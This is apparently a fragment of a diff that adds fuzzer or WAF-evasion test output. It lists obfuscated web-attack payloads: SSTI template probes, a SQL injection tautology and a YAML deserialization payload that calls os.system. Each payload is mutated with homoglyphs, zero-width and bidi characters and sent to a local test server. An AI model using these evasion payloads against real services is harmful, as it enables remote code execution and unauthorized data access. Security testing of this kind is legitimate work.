+    "url": "http://127.0.0.1:9091/?q=%7C%7B%7B%E2%80%8B7%2A%E2%80%8C7%7D%E2%81%A0%7D%E2%9F%A9%EF%BB%BF",
+    "http": 200
+  },
+  {
+    "base": "ssti-config",
+    "composition": [
+      "homoglyph",
+      "dagger_split",
+      "bidi_override"
+    ],
+    "mutated": "‮｛｛coψnfi⊗g․_Ψ_clℏass⊗__․ℏ__iΨnit†__․φ__gφlob⊗alsφ__｝φ｝",
+    "url": "http://127.0.0.1:9091/?q=%E2%80%AE%EF%BD%9B%EF%BD%9Bco%CF%88nfi%E2%8A%97g%E2%80%A4_%CE%A8_cl%E2%84%8Fass%E2%8A%97__%E2%80%A4%E2%84%8F__i%CE%A8nit%E2%80%A0__%E2%80%A4%CF%86__g%CF%86lob%E2%8A%97als%CF%86__%EF%BD%9D%CF%86%EF%BD%9D",
+    "http": 200
+  },
+  {
+    "base": "sqli-taut",
+    "composition": [
+      "homoglyph",
+      "overlong_utf8",
+      "dagger_split"
+    ],
+    "mutated": "admiφn′ ⊗OR ℏ′1′†﹦′1φ",
+    "url": "http://127.0.0.1:9091/?user=admi%CF%86n%E2%80%B2%20%E2%8A%97OR%20%E2%84%8F%E2%80%B21%E2%80%B2%E2%80%A0%EF%B9%A6%E2%80%B21%CF%86",
+    "http": 200
+  },
+  {
+    "base": "deser-yaml",
+    "composition": [
+      "homoglyph",
+      "zero_width",
+      "bra_prefix"
+    ],
+    "mutated": "⟨ψ|!!p⁠yt⁠ho‍n∕⁠ob⁠je‍ct⁠∕n﻿ew‌։o‌s․﻿sy‌st​em‌ [​″i​d″‌]",
+    "url": "http://127.0.0.1:9091/?data=%E2%9F%A8%CF%88%7C%21%21p%E2%81%A0yt%E2%81%A0ho%E2%80%8Dn%E2%88%95%E2%81%A0ob%E2%81%A0je%E2%80%8Dct%E2%81%A0%E2%88%95n%EF%BB%BFew%E2%80%8C%D6%89o%E2%80%8Cs%E2%80%A4%EF%BB%BFsy%E2%80%8Cst%E2%80%8Bem%E2%80%8C%20%5B%E2%80%8B%E2%80%B3i%E2%80%8Bd%E2%80%B3%E2%80%8C%5D",
+    "http": 200
+  },
+  {
+    "base": "deser-yaml",
+    "composition": [
+      "zero_width",
+      "overlong_utf8"
+    ],
+    "mutated": "!!p‍yt﻿ho⁠n%C0%AF‍ob‌je﻿ct‍%C0%AFn​ew​:o﻿s.﻿sy﻿st⁠em⁠ [‌\"i⁠d\"‍]",
+    "url": "http://127.0.0.1:9091/?data=%21%21p%E2%80%8Dyt%EF%BB%BFho%E2%81%A0n%25C0%25AF%E2%80%8Dob%E2%80%8Cje%EF%BB%BFct%E2%80%8D%25C0%25AFn%E2%80%8Bew%E2%80%8B%3Ao%EF%BB%BFs.%EF%BB%BFsy%EF%BB%BFst%E2%81%A0em%E2%81%A0%20%5B%E2%80%8C%22i%E2%81%A0d%22%E2%80%8D%5D",
+    "http": 200
+  }
+]
